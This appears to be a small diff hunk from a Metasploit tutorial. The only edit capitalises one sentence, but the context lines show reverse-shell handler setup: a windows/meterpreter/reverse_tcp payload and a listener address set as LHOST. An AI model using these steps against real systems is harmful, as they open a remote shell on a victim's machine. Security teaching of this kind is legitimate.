@@ -28,7 +28,7 @@ This is a very generic handler that is used in metasploit
 
 > set payload windows/meterpreter/reverse_tcp
 
-the file path used here is the one you created in the first command
+The file path used here is the one you created in the first command
 
 > set LHOST 192.168.195.72
 
